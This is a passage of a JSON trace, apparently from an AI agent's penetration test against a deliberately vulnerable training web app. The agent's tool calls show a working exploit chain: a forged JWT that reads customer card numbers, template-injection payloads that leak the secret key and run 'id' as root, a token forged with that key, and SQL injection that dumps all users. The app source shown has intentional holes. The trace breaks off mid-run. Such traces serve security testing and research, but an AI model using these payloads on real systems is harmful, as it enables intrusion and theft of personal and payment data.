+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "GET",
+          "path": "/get/2"
+        },
+        "output": "<artifact name=\"response R06\">\n{\"request_id\": \"R06\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"cc_num\\\": \\\"3088793192304391\\\", \\n  \\\"email\\\": \\\"brittanyhill@hotmail.com\\\", \\n  \\\"firstname\\\": \\\"Kara\\\", \\n  \\\"id\\\": 2, \\n  \\\"lastname\\\": \\\"Kemp\\\", \\n  \\\"username\\\": \\\"martineznorma\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 702,
+        "tokens_out": 3369
+      },
+      {
+        "step": 10,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "GET",
+          "path": "/get/3"
+        },
+        "output": "<artifact name=\"response R07\">\n{\"request_id\": \"R07\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"cc_num\\\": \\\"3337073732822189\\\", \\n  \\\"email\\\": \\\"hallrobert@gmail.com\\\", \\n  \\\"firstname\\\": \\\"Monica\\\", \\n  \\\"id\\\": 3, \\n  \\\"lastname\\\": \\\"Gray\\\", \\n  \\\"username\\\": \\\"olsoncaitlin\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 702,
+        "tokens_out": 3369
+      },
+      {
+        "step": 10,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "GET",
+          "path": "/get/4"
+        },
+        "output": "<artifact name=\"response R08\">\n{\"request_id\": \"R08\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"cc_num\\\": \\\"3112412767783729\\\", \\n  \\\"email\\\": \\\"jenkinstracy@hotmail.com\\\", \\n  \\\"firstname\\\": \\\"Elizabeth\\\", \\n  \\\"id\\\": 4, \\n  \\\"lastname\\\": \\\"Flores\\\", \\n  \\\"username\\\": \\\"dleon\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 702,
+        "tokens_out": 3369
+      },
+      {
+        "step": 10,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "GET",
+          "path": "/get/5"
+        },
+        "output": "<artifact name=\"response R09\">\n{\"request_id\": \"R09\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"cc_num\\\": \\\"4188137348925\\\", \\n  \\\"email\\\": \\\"yangcody@yahoo.com\\\", \\n  \\\"firstname\\\": \\\"Shaun\\\", \\n  \\\"id\\\": 5, \\n  \\\"lastname\\\": \\\"Sawyer\\\", \\n  \\\"username\\\": \\\"gwagner\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 702,
+        "tokens_out": 3369
+      },
+      {
+        "step": 11,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "id": 1
+          },
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "POST",
+          "path": "/fetch/customer"
+        },
+        "output": "<artifact name=\"response R10\">\n{\"request_id\": \"R10\", \"status\": 403, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"Invalid Token\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5696,
+        "tokens_out": 2167
+      },
+      {
+        "step": 11,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "search": "millerjessica"
+          },
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+          },
+          "method": "POST",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"response R11\">\n{\"request_id\": \"R11\", \"status\": 403, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"Invalid Token\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5696,
+        "tokens_out": 2167
+      },
+      {
+        "step": 11,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/nonexistent{{7*7}}probe"
+        },
+        "output": "<artifact name=\"response R12\">\n{\"request_id\": \"R12\", \"status\": 404, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n    <head>\\n    <title>Error</title>\\n    </head>\\n    <body>\\n    <h1>Oops that page doesn't exist!!</h1>\\n    <h3>http://target:5050/nonexistent49probe</h3>\\n    </body>\\n    </html>\\n    \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5696,
+        "tokens_out": 2167
+      },
+      {
+        "step": 12,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/",
+          "query": {
+            "probe": "{{13*13}}"
+          }
+        },
+        "output": "<artifact name=\"response R13\">\n{\"request_id\": \"R13\", \"status\": 200, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE html>\\n<html lang=\\\"en\\\">\\n<head>\\n    <meta charset=\\\"UTF-8\\\">\\n    <title>Index Page</title>\\n</head>\\n<body>\\n    <p>You have reached the Vulnerable App.</p>\\n    <p>Here are the list of urls you would need while using this application</p>\\n    <ul>\\n        \\n            <li><a href = \\\"/register/customer\\\">/register/customer</a> - reg_user - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/register/user\\\">/register/user</a> - reg_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/fetch/customer\\\">/fetch/customer</a> - fetch_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/xxe_uploader\\\">/xxe_uploader</a> - hello - Allowed Methods: HEAD,POST,OPTIONS,GET</li>\\n        \\n            <li><a href = \\\"/yaml_hammer\\\">/yaml_hammer</a> - yaml_hammer - Allowed Methods: POST,OPTIONS</li>\\n        \\n            <li><a href = \\\"/search\\\">/search</a> - search_customer - Allowed Methods: POST,OPTIONS</li>\\n        \\n           \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5091,
+        "tokens_out": 600
+      },
+      {
+        "step": 12,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/zz{{config}}"
+        },
+        "output": "<artifact name=\"response R14\">\n{\"request_id\": \"R14\", \"status\": 404, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n    <head>\\n    <title>Error</title>\\n    </head>\\n    <body>\\n    <h1>Oops that page doesn't exist!!</h1>\\n    <h3>http://target:5050/zz&lt;Config {&#39;JSON_AS_ASCII&#39;: True, &#39;USE_X_SENDFILE&#39;: False, &#39;SQLALCHEMY_DATABASE_URI&#39;: &#39;sqlite:///test.db&#39;, &#39;SQLALCHEMY_TRACK_MODIFICATIONS&#39;: None, &#39;SQLALCHEMY_POOL_SIZE&#39;: None, &#39;SQLALCHEMY_POOL_TIMEOUT&#39;: None, &#39;SESSION_COOKIE_PATH&#39;: None, &#39;SQLALCHEMY_RECORD_QUERIES&#39;: None, &#39;SESSION_COOKIE_DOMAIN&#39;: None, &#39;SESSION_COOKIE_NAME&#39;: &#39;session&#39;, &#39;SQLALCHEMY_BINDS&#39;: None, &#39;SQLALCHEMY_POOL_RECYCLE&#39;: None, &#39;SESSION_REFRESH_EACH_REQUEST&#39;: True, &#39;LOGGER_HANDLER_POLICY&#39;: &#39;always&#39;, &#39;SQLALCHEMY_MAX_OVERFLOW&#39;: None, &#39;LOGGER_NAME&#39;: &#39;__main__&#39;, &#39;SQLALCHEMY_COMMIT_ON_TEARDOWN&#39;: False, &#39;DEBUG&#39;: False, &#39;SECRET_KEY_HMAC&#39;: &#39;secret&#39;, &#39;SECRET_KEY&#39;: &#39;F12Zr47j\\\\x03yX R~X@H!jmM]\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5091,
+        "tokens_out": 600
+      },
+      {
+        "step": 13,
+        "tool": "run_oracle",
+        "input": {
+          "kind": "template_injection",
+          "param": "probe",
+          "path": "/zz-QQ{{9973*997}}"
+        },
+        "output": "<artifact name=\"oracle template_injection\">\n{\"verdict\": \"confirmed\", \"kind\": \"template_expression_evaluated\", \"detail\": \"'{{397*112}}' came back as 44464 and its control '{{397x112}}' did not: the value is evaluated by a template engine\", \"request_ids\": [\"R15\", \"R16\", \"R17\", \"R18\"], \"artifact\": {}, \"note\": \"\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3483,
+        "tokens_out": 516
+      },
+      {
+        "step": 13,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "password": "admin123",
+            "username": "admin"
+          },
+          "method": "POST",
+          "path": "/login"
+        },
+        "output": "<artifact name=\"response R19\">\n{\"request_id\": \"R19\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\\"Authenticated\\\": true, \\\"User\\\": \\\"admin\\\"}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3483,
+        "tokens_out": 516
+      },
+      {
+        "step": 14,
+        "tool": "grep",
+        "input": {
+          "pattern": "def |Authorization|SECRET|algorithms|decode|encode"
+        },
+        "output": "<artifact name=\"grep\">\napp/app.py:26: app.config['SECRET_KEY_HMAC'] = 'secret'\napp/app.py:27: app.config['SECRET_KEY_HMAC_2'] = 'am0r3C0mpl3xK3y'\napp/app.py:39: def __repr__(self):\napp/app.py:52: def __repr__(self):\napp/app.py:56: def setup_users():\napp/app.py:74: cust.password = str(base64.b64encode(os.urandom(16)))\napp/app.py:80: def get_exp_date():\napp/app.py:84: def verify_jwt(token):\napp/app.py:86: decoded = jwt.decode(token, app.config['SECRET_KEY_HMAC'], verify=True, issuer = 'we45', leeway=10, algorithms=['HS256'])\napp/app.py:87: print(\"JWT Token from API: {0}\".format(decoded))\napp/app.py:96: def insecure_verify(token):\napp/app.py:97: decoded = jwt.decode(token, verify = False)\napp/app.py:98: print(decoded)\napp/app.py:102: def pnf(e):\napp/app.py:116: def has_no_empty_params(rule):\napp/app.py:122: def sitemap():\napp/app.py:135: def reg_customer():\napp/app.py:151: def reg_user():\napp/app.py:171: def login():\napp/app.py:174: If you enter a valid username and password, a JWT token is returned in the HTTP Response in the Authorization header.\napp/app.py:184: auth_token = jwt.encode({'user': username, 'exp': get_exp_date(), 'nbf': datetime.datetime.utcnow(), 'iss': 'we45', 'iat': datetime.datetime.utcnow()}, app.config['SECRET_KEY_HMAC'], algorithm='HS256'\napp/app.py:187: resp.headers['Authorization'] = \"{0}\".format(auth_token)\napp/app.py:197: def fetch_customer():\napp/app.py:198: token = request.headers.get('Authorization')\napp/app.py:222: def get_customer(cust_id):\napp/app.py:223: token = request.headers.get('Authorization')\napp/app.py:247: def search_customer():\napp/app.py:248: token = request.headers.get('Authorization')\napp/app.py:285: def index():\napp/app.py:291: def hello():\napp/app.py:311: def yaml_upload():\napp/app.py:316: def yaml_hammer():\ntests/e2e_zap.py:22: auth_token = login.headers['Authorization']\ntests/e2e_zap.py:23: auth_header = {\"Authorization\": auth_token}\n</artifact>",
+        "error": false,
+        "tokens_in": 3706,
+        "tokens_out": 241
+      },
+      {
+        "step": 15,
+        "tool": "run_oracle",
+        "input": {
+          "kind": "jwt_signature_not_verified",
+          "path": "/get/1",
+          "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.aaaa"
+        },
+        "output": "<artifact name=\"oracle jwt_signature_not_verified\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"jwt_forged_token_accepted\", \"detail\": \"the real token was not accepted at this endpoint (status 500)\", \"request_ids\": [\"R20\", \"R21\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3471,
+        "tokens_out": 1175
+      },
+      {
+        "step": 15,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "search": "millerjessica' OR '1'='1"
+          },
+          "method": "POST",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"response R22\">\n{\"request_id\": \"R22\", \"status\": 403, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"Not Authenticated!\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3471,
+        "tokens_out": 1175
+      },
+      {
+        "step": 15,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "password": "ProofPass123!",
+            "username": "probeuser1"
+          },
+          "method": "POST",
+          "path": "/register/user"
+        },
+        "output": "<artifact name=\"response R23\">\n{\"request_id\": \"R23\", \"status\": 404, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"__init__() takes exactly 1 argument (3 given)\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3471,
+        "tokens_out": 1175
+      },
+      {
+        "step": 15,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/xxe"
+        },
+        "output": "<artifact name=\"response R24\">\n{\"request_id\": \"R24\", \"status\": 200, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n<head>\\n    <title>Website</title>\\n<style>\\n@import url(http://fonts.googleapis.com/css?family=Amatic+SC:700);\\n \\nbody{\\n    text-align: center;    \\n}\\nh1{\\n    font-family: 'Amatic SC', cursive;\\n    font-weight: normal;\\n    color: #FF4500;\\n    font-size: 2.5em;\\n}\\n \\n</style>\\n \\n</head>\\n<body>\\n \\n \\n<div class=\\\"block1\\\">\\n<form action = \\\"/xxe_uploader\\\" method = \\\"POST\\\" enctype = \\\"multipart/form-data\\\">\\n\\t<h1>XXE </h1>\\n  \\t<h2>Here is an interesting quote for you: </h2>\\n  \\t<p>\\n\\t\\t\\\"The limits of my language are the limits of my mind. All I know is what I have words for.\\\"\\n  \\t</p>\\n      \\n         <input type = \\\"file\\\" name = \\\"file\\\" />\\n         <input type = \\\"submit\\\"/>\\n\\n<!--<img src=\\\"http://www.naturalprogramming.com/images/smilingpython.gif\\\">-->\\n</div>\\n\\n \\n</body>\\n</html>\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3471,
+        "tokens_out": 1175
+      },
+      {
+        "step": 16,
+        "tool": "read_file",
+        "input": {
+          "end": 115,
+          "path": "app/app.py",
+          "start": 80
+        },
+        "output": "<artifact name=\"app/app.py:80-115 of 339\">\n  80 | def get_exp_date():\n  81 |     exp_date = datetime.datetime.utcnow() + datetime.timedelta(minutes = 240)\n  82 |     return exp_date\n  83 | \n  84 | def verify_jwt(token):\n  85 |     try:\n  86 |         decoded = jwt.decode(token, app.config['SECRET_KEY_HMAC'], verify=True, issuer = 'we45', leeway=10, algorithms=['HS256'])\n  87 |         print(\"JWT Token from API: {0}\".format(decoded))\n  88 |         return True\n  89 |     except DecodeError:\n  90 |         print(\"Error in decoding token\")\n  91 |         return False\n  92 |     except MissingRequiredClaimError as e:\n  93 |         print('Claim required is missing: {0}'.format(e))\n  94 |         return False\n  95 | \n  96 | def insecure_verify(token):\n  97 |     decoded = jwt.decode(token, verify = False)\n  98 |     print(decoded)\n  99 |     return True\n 100 | \n 101 | @app.errorhandler(404)\n 102 | def pnf(e):\n 103 |     template = '''<html>\n 104 |     <head>\n 105 |     <title>Error</title>\n 106 |     </head>\n 107 |     <body>\n 108 |     <h1>Oops that page doesn't exist!!</h1>\n 109 |     <h3>%s</h3>\n 110 |     </body>\n 111 |     </html>\n 112 |     ''' % request.url\n 113 | \n 114 |     return render_template_string(template, dir = dir, help = help, locals = locals),404\n 115 | \n</artifact>",
+        "error": false,
+        "tokens_in": 4459,
+        "tokens_out": 354
+      },
+      {
+        "step": 16,
+        "tool": "read_file",
+        "input": {
+          "end": 250,
+          "path": "app/app.py",
+          "start": 218
+        },
+        "output": "<artifact name=\"app/app.py:218-250 of 339\">\n 218 |                 return jsonify({'Error': 'Invalid Request'}),400\n 219 | \n 220 | \n 221 | @app.route('/get/<cust_id>', methods = ['GET'])\n 222 | def get_customer(cust_id):\n 223 |     token = request.headers.get('Authorization')\n 224 |     if not token:\n 225 |         return jsonify({'Error': 'Not Authenticated!'}), 403\n 226 |     else:\n 227 |         if not insecure_verify(token):\n 228 |             return jsonify({'Error': 'Invalid Token'}), 403\n 229 |         else:\n 230 |             if cust_id:\n 231 |                 customer_record = Customer.query.get(cust_id)\n 232 |                 if customer_record:\n 233 |                     customer_dict = {'id': customer_record.id, 'firstname': customer_record.first_name,\n 234 |                                  'lastname': customer_record.last_name, 'email': customer_record.email,\n 235 |                                  'cc_num': customer_record.ccn, 'username': customer_record.username\n 236 |                                 }\n 237 |                     return jsonify(customer_dict),200\n 238 |                 else:\n 239 |                     return jsonify({'Error': 'No Customer Found'}),404\n 240 |             else:\n 241 |                 return jsonify({'Error': 'Invalid Request'}),400\n 242 | \n 243 | \n 244 | \n 245 | \n 246 | @app.route('/search', methods = ['POST'])\n 247 | def search_customer():\n 248 |     token = request.headers.get('Authorization')\n 249 |     if not token:\n 250 |         return jsonify({'Error': 'Not Authenticated!'}),403\n</artifact>",
+        "error": false,
+        "tokens_in": 4459,
+        "tokens_out": 354
+      },
+      {
+        "step": 17,
+        "tool": "read_file",
+        "input": {
+          "end": 339,
+          "path": "app/app.py",
+          "start": 245
+        },
+        "output": "<artifact name=\"app/app.py:245-339 of 339\">\n 245 | \n 246 | @app.route('/search', methods = ['POST'])\n 247 | def search_customer():\n 248 |     token = request.headers.get('Authorization')\n 249 |     if not token:\n 250 |         return jsonify({'Error': 'Not Authenticated!'}),403\n 251 |     else:\n 252 |         if not verify_jwt(token):\n 253 |             return jsonify({'Error': 'Invalid Token'}),403\n 254 |         else:\n 255 |             content = request.json\n 256 |             results = []\n 257 |             if content:\n 258 |                 try:\n 259 |                     search_term = content['search']\n 260 |                     print(search_term)\n 261 |                     str_query = \"SELECT first_name, last_name, username FROM customer WHERE username = '%s';\" % search_term\n 262 |                     # mycust = Customer.query.filter_by(username = search_term).first()\n 263 |                     # return jsonify({'Customer': mycust.username, 'First Name': mycust.first_name}),200\n 264 | \n 265 |                     search_query = db.engine.execute(str_query)\n 266 |                     for result in search_query:\n 267 |                         results.append(list(result))\n 268 |                     print(results)\n 269 |                     return jsonify(results),200\n 270 |                 except Exception as e:\n 271 |                     template = '''<html>\n 272 |                         <head>\n 273 |                         <title>Error</title>\n 274 |                         </head>\n 275 |                         <body>\n 276 |                         <h1>Oops Error Occurred</h1>\n 277 |                         <h3>%s</h3>\n 278 |                         </body>\n 279 |                         </html>\n 280 |                         ''' % str(e)\n 281 |                     return render_template_string(template, dir=dir, help=help, locals=locals), 404\n 282 | \n 283 | \n 284 | @app.route(\"/xxe\")\n 285 | def index():\n 286 |     return render_template(\n 287 |         'test.html')\n 288 | \n 289 | \n 290 | @app.route(\"/xxe_uploader\", methods=['GET', 'POST'])  # /<string:name>/\")\n 291 | def hello():\n 292 |     if request.method == 'POST':\n 293 | \n 294 |         f = request.files['file']\n 295 |         rand = random.randint(1, 100)\n 296 |         fname = secure_filename(f.filename)\n 297 |         fname = str(rand) + fname  # change file name\n 298 |         cwd = os.getcwd()\n 299 |         file_path = cwd + '/Files/' + fname\n 300 |         f.save(file_path)  # save file locally\n 301 | \n 302 |         # Access saved file\n 303 |         document = Document(file_path)\n 304 |         for para in document.paragraphs:\n 305 |             print (para.text)  # '\\n\\n'.join([para.text for paragraph in document.paragraphs])\n 306 | \n 307 |     # return \"file uploaded successfully\"\n 308 |     return render_template('view.html', name=para.text)\n 309 | \n 310 | @app.route(\"/yaml\")\n 311 | def yaml_upload():\n 312 |     return render_template(\n 313 |         'yaml_test.html')\n 314 | \n 315 | @app.route(\"/yaml_hammer\", methods = ['POST'])\n 316 | def yaml_hammer():\n 317 |     if request.method == \"POST\":\n 318 |         f = request.files['file']\n 319 |         rand = random.randint(1, 100)\n 320 |         fname = secure_filename(f.filename)\n 321 |         fname = str(rand) + fname  # change file name\n 322 |         cwd = os.getcwd()\n 323 |         file_path = cwd + '/Files/' + fname\n 324 |         f.save(file_path)  # save file locally\n 325 | \n 326 |         with open(file_path, 'r') as yfile:\n 327 |             y = yfile.read()\n 328 | \n 329 |         ydata = yaml.load(y)\n 330 | \n 331 |     return render_template('view.html', name = json.dumps(ydata))\n 332 | \n 333 | \n 334 | \n 335 | if __name__ == \"__main__\":\n 336 |     http_server = HTTPServer(WSGIContainer(app))\n 337 |     http_server.listen(app_port)\n 338 |     IOLoop.instance().start()\n 339 |     # app.run(debug = True, host = '0.0.0.0', port = app_port)\n</artifact>",
+        "error": false,
+        "tokens_in": 4539,
+        "tokens_out": 1275
+      },
+      {
+        "step": 17,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/zz{{config['SECRET_KEY_HMAC']}}"
+        },
+        "output": "<artifact name=\"response R25\">\n{\"request_id\": \"R25\", \"status\": 404, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n    <head>\\n    <title>Error</title>\\n    </head>\\n    <body>\\n    <h1>Oops that page doesn't exist!!</h1>\\n    <h3>http://target:5050/zzsecret</h3>\\n    </body>\\n    </html>\\n    \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4539,
+        "tokens_out": 1275
+      },
+      {
+        "step": 18,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/zz{{cycler.__init__.__globals__.os.popen('id').read()}}"
+        },
+        "output": "<artifact name=\"response R26\">\n{\"request_id\": \"R26\", \"status\": 500, \"headers\": {\"Content-Type\": \"text/html\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<!DOCTYPE HTML PUBLIC \\\"-//W3C//DTD HTML 3.2 Final//EN\\\">\\n<title>500 Internal Server Error</title>\\n<h1>Internal Server Error</h1>\\n<p>The server encountered an internal error and was unable to complete your request.  Either the server is overloaded or there is an error in the application.</p>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1423,
+        "tokens_out": 3787
+      },
+      {
+        "step": 19,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/zz{{config.__class__.__init__.__globals__.os.popen('id').read()}}"
+        },
+        "output": "<artifact name=\"response R27\">\n{\"request_id\": \"R27\", \"status\": 404, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n    <head>\\n    <title>Error</title>\\n    </head>\\n    <body>\\n    <h1>Oops that page doesn't exist!!</h1>\\n    <h3>http://target:5050/zzuid=0(root) gid=0(root) groups=0(root)\\n</h3>\\n    </body>\\n    </html>\\n    \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3653,
+        "tokens_out": 332
+      },
+      {
+        "step": 20,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "search": "millerjessica"
+          },
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJ3ZTQ1IiwiZXhwIjo5OTk5OTk5OTk5fQ.6GbGXe0nQ2vXb0J8ve4B3hF6XcRnYw4VfP0rQ0oQ0r8"
+          },
+          "method": "POST",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"response R28\">\n{\"request_id\": \"R28\", \"status\": 403, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"{\\n  \\\"Error\\\": \\\"Invalid Token\\\"\\n}\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3915,
+        "tokens_out": 298
+      },
+      {
+        "step": 21,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/zz{{cycler.__init__.__globals__.__builtins__.__import__('jwt').encode({'iss':'we45','exp':9999999999},'secret',algorithm='HS256')}}"
+        },
+        "output": "<artifact name=\"response R29\">\n{\"request_id\": \"R29\", \"status\": 404, \"headers\": {\"Content-Type\": \"text/html; charset=utf-8\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"<html>\\n    <head>\\n    <title>Error</title>\\n    </head>\\n    <body>\\n    <h1>Oops that page doesn't exist!!</h1>\\n    <h3>http://target:5050/zzeyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJ3ZTQ1IiwiZXhwIjo5OTk5OTk5OTk5fQ.qouCsW02PYrmQvwjf5yaZVvFFHq6XUomXwywE4GXpWs</h3>\\n    </body>\\n    </html>\\n    \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2388,
+        "tokens_out": 952
+      },
+      {
+        "step": 22,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "search": "millerjessica"
+          },
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJ3ZTQ1IiwiZXhwIjo5OTk5OTk5OTk5fQ.qouCsW02PYrmQvwjf5yaZVvFFHq6XUomXwywE4GXpWs"
+          },
+          "method": "POST",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"response R30\">\n{\"request_id\": \"R30\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"[\\n  [\\n    \\\"Nathan\\\", \\n    \\\"Young\\\", \\n    \\\"millerjessica\\\"\\n  ]\\n]\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2031,
+        "tokens_out": 545
+      },
+      {
+        "step": 22,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "search": "millerjessica' OR '1'='1"
+          },
+          "headers": {
+            "Authorization": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJ3ZTQ1IiwiZXhwIjo5OTk5OTk5OTk5fQ.qouCsW02PYrmQvwjf5yaZVvFFHq6XUomXwywE4GXpWs"
+          },
+          "method": "POST",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"response R31\">\n{\"request_id\": \"R31\", \"status\": 200, \"headers\": {\"Content-Type\": \"application/json\", \"Server\": \"TornadoServer/4.5.1\"}, \"body\": \"[\\n  [\\n    \\\"Nathan\\\", \\n    \\\"Young\\\", \\n    \\\"millerjessica\\\"\\n  ], \\n  [\\n    \\\"Kara\\\", \\n    \\\"Kemp\\\", \\n    \\\"martineznorma\\\"\\n  ], \\n  [\\n    \\\"Monica\\\", \\n    \\\"Gray\\\", \\n    \\\"olsoncaitlin\\\"\\n  ], \\n  [\\n    \\\"Elizabeth\\\", \\n    \\\"Flores\\\", \\n    \\\"dleon\\\"\\n  ], \\n  [\\n    \\\"Shaun\\\", \\n    \\\"Sawyer\\\", \\n    \\\"gwagner\\\"\\n  ]\\n]\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 2031,
+        "tokens_out": 545
+      },
+      {
+        "step": 23,
+        "tool": "run_oracle",
+        "input": {
+          "base_value": "millerjessica",
+          "kind": "sql_boolean",
+          "param": "search",
+          "path": "/search"
+        },
+        "output": "<artifact name=\"oracle sql_boolean\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"boolean_differential\", \"detail\": \"no TRUE/FALSE pair separated from each other against the baseline\", \"request_ids\": [\"R32\", \"R33\", \"R34\", \"R35\", \"R36\", \"R37\", \"R38\", \"R39\", \"R40\", \"R41\", \"R42\", \"R43\", \"R44\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1687,
+        "tokens_out": 573
+      },
+      {
+        "step": 23,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/yaml"
+        },
